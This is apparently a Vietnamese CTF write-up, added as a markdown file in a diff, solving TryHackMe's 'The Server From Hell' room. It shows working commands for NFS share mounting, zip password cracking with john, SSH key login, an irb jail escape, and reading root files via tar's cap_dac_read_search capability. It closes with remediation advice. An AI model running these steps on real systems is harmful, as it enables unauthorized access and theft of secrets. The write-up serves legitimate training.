@@ -1,0 +1,148 @@
+---
+title: 'The Server From Hell'
+description: 'Một câu đố banner cổng dẫn tới một NFS export cấu hình sai chứa zip backup crack được kèm SSH key; SSH giấu trên cổng không chuẩn sau các banner mồi và đổ vào một irb jail Ruby ta thoát ra, rồi capability cap_dac_read_search của tar đọc root flag.'
+date: 2026-02-27
+platform: tryhackme
+room: 'The Server From Hell'
+roomUrl: 'https://tryhackme.com/room/theserverfromhell'
+difficulty: medium
+tags:
+  - 'nfs'
+  - 'network-protocol'
+  - 'password-cracking'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'world-readable secret file'
+  - 'weak credentials'
+  - 'insecure privileged service'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "The Server From Hell" trên TryHackMe — một box cố tình gây khó chịu, giấu bước kế tiếp ở mọi khúc. Một câu đố banner trỏ tới một NFS share cấu hình sai, một zip backup crack được trao một SSH key, SSH bị chôn trên một cổng không chuẩn sau các banner giả và đưa ta vào một irb jail Ruby, và một capability trên_ _`tar`_ _đọc root flag._
+
+> The Server From Hell là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Mọi flag và mật khẩu zip hiển thị dưới dạng `THM{<redacted>}` / `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 1337 bảo bạn in banner của 100 cổng đầu → một cái vẽ ra một trollface ASCII viết **“go to port 12345”** → cổng 12345 gợi ý một **NFS cấu hình sai** → `showmount -e` + mount lộ ra `backup.zip` → crack nó (`zip2john` + `john`) để lấy **SSH key** của `hades` và một hint `2500-4500` → SSH không ở 22; giữa nhiều **banner SSH mồi** trong dải đó, `OpenSSH` thật nằm ở **3333**, đưa vào một **irb jail Ruby** → thoát bằng `system "..."` để lấy user flag và một bash shell → `/bin/tar` mang **`cap_dac_read_search+ep`**, nên tar đọc `/root/root.txt` vượt qua quyền file (root flag).
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Chỉ cổng 1337 trả lời, với một câu đố:
+
+```text
+nmap -sC -sV -p 1337 $IP
+# Welcome traveller... find the trollface, hiding in the first 100 ports
+# Try printing the banners from the ports
+```
+
+Lấy banner của từng cổng trong 100 cổng đầu in ra một trollface ASCII-art, và chôn trong bức vẽ là chỉ dẫn **“go to port 12345”**:
+
+```text
+for i in {1..100}; do (sleep 1; echo "get /") | telnet $IP $i | grep 550 >> x; done
+cat x   # trollface ASCII -> "... go to port 12345 ..."
+```
+
+Banner của cổng 12345 là gợi ý thật: _“NFS shares are cool, especially when they are misconfigured — it's on the standard port.”_
+
+### **Lỗ hổng**
+
+Box này là một chồng cấu hình sai và gây nhiễu hơn là một CVE: một NFS export ai cũng đọc được, một zip backup mã hoá yếu, SSH giấu sau banner mồi, một restricted shell `irb` không thực sự là jail, và một file capability cấp quá tay trên `tar`.
+
+<Callout type="insight">
+
+Hai điểm đáng học: (1) “SSH jail” là một prompt `irb` Ruby — nhưng `irb` là một interpreter đầy đủ, nên `system "/bin/bash"` đi thẳng ra. (2) Leo thang là một **Linux capability**, không phải SUID: `/bin/tar` với `cap_dac_read_search+ep` có thể bỏ qua kiểm tra quyền đọc file, nên tar `/root/root.txt` rồi giải nén sẽ đọc được một file bạn vốn không đọc được. `getcap -r /` nên nằm cạnh lượt quét SUID của bạn.
+
+</Callout>
+
+### **Bước 1 — mount NFS share, crack zip backup**
+
+```text
+showmount -e $IP                 # /home/nfs *
+sudo mount -t nfs $IP:/home/nfs /mnt/nfs
+# /mnt/nfs/backup.zip  (encrypted)
+zip2john backup.zip > hash.txt
+john --wordlist=rockyou.txt hash.txt   # password: <redacted>
+unzip backup.zip   # home/hades/.ssh/{id_rsa,authorized_keys,hint.txt,flag.txt}
+cat home/hades/.ssh/flag.txt   # THM{<redacted>}
+```
+
+`hint.txt` ghi `2500-4500` — một dải cổng.
+
+### **Bước 2 — tìm SSH thật giữa các mồi → thoát irb jail (user flag)**
+
+SSH không ở 22, và quét `2500-4500` trả về một đống banner SSH **giả** (DrayTek, Bitvise, số protocol bịa). Cái thật là `OpenSSH 7.6p1 Ubuntu` thật trên **3333**:
+
+```text
+nmap -sV -p 2500-4500 -Pn $IP | grep ssh   # 3333/tcp open ssh OpenSSH 7.6p1
+ssh -i id_rsa hades@$IP -p 3333             # -> "Welcome to hell" ... irb(main):001:0>
+```
+
+Shell là một prompt `irb` Ruby. Vì `irb` thực thi Ruby, chỉ cần gọi ra OS:
+
+```text
+irb(main):001:0> system "cat user.txt"
+# THM{<redacted>}
+irb(main):002:0> system "/bin/bash"
+hades@hell:~$ id   # uid=1002(hades)
+```
+
+### **Bước 3 — capability của tar đọc root flag**
+
+Không có SUID hay cron hữu dụng, nhưng `getcap` tìm ra vấn đề:
+
+```text
+hades@hell:~$ getcap -r / 2>/dev/null
+# /bin/tar = cap_dac_read_search+ep
+```
+
+`cap_dac_read_search` cho `tar` bỏ qua kiểm tra quyền đọc. Archive root flag (mà `hades` không đọc trực tiếp được) và giải nén:
+
+```text
+cd /tmp
+tar -cvf myflag.tar /root/root.txt
+tar -xvf myflag.tar
+cat root/root.txt   # THM{<redacted>}
+```
+
+Cách này khôi phục **root flag** qua một capability đọc file tuỳ ý; đó không phải một root shell tương tác (một shell đầy đủ cần primitive khác), nhưng nó đọc được bất kỳ file nào thuộc root — gồm `/etc/shadow` hay SSH key cho một lần leo thang thật.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 \~8.1** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N`). Một NFS export ai cũng đọc được làm lộ một backup chứa SSH key, và một mật khẩu zip yếu khiến nó dễ dàng khôi phục — cho truy cập đã xác thực. Capability `cap_dac_read_search` trên `tar` sau đó cho phép đọc bất kỳ file nào trên hệ thống dưới quyền user thấp, phơi bày `/root`, `/etc/shadow`, và mọi bí mật — xâm phạm tính bí mật hoàn toàn và một đường rõ ràng lên root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Siết NFS export.** Không bao giờ export một thư mục home/backup ra `*`; giới hạn cho host cụ thể với `root_squash` và quyền tối thiểu, và đừa key material khỏi lưu trữ chia sẻ.
+- **Dùng mật khẩu zip/archive mạnh** hoặc đừng password-protect bí mật — mã hoá đúng cách và quản lý khóa.
+- **Gỡ bỏ file capability nguy hiểm.** `cap_dac_read_search` trên `tar` là một primitive đọc file tuỳ ý; audit bằng `getcap -r /` và gỡ bỏ bất cứ thứ gì không cần.
+- **Một restricted shell phải thực sự giới hạn.** Một REPL `irb`/ngôn ngữ không phải là jail — dùng một restricted shell đã kiểm chứng và bỏ quyền truy cập interpreter.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Đọc banner.** Cả phần mở đầu là một cuộc săn tìm mã hoá trong banner dịch vụ và ASCII art.
+- **Mồi làm tốn thời gian, không phải key.** Fingerprint dịch vụ cho đúng — cái OpenSSH thật duy nhất nấp giữa đống giả.
+- **Một REPL là một shell.** Prompt `irb`, `python`, `node` đều thoát qua `system`/`exec`.
+- **`getcap -r /`** **là bắt buộc khi privesc.** `cap_dac_read_search` trên tar đọc bất cứ thứ gì — cả flag.
+
+The Server From Hell thuần là obfuscation-như-độ-khó, nhưng mỗi lớp là một cấu hình sai thật, đáng học. Cảm ơn đã đọc.
